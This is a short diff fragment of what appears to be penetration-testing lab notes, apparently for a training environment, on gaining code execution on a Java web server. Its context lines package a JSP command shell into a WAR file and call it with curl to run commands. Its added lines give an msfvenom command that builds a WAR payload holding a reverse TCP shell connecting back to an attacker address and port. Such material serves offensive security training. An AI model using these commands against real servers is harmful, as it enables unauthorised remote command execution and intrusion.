@@ -67,3 +67,8 @@ if (request.getParameter("cmd") != null) {
 ```
 zip -r backup.war cmd.jsp  
 curl http://web01.inlanefreight.local:8180/backup/cmd.jsp?cmd=id
+
+or 
+```
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.15 LPORT=4443 -f war > backup.war
+```
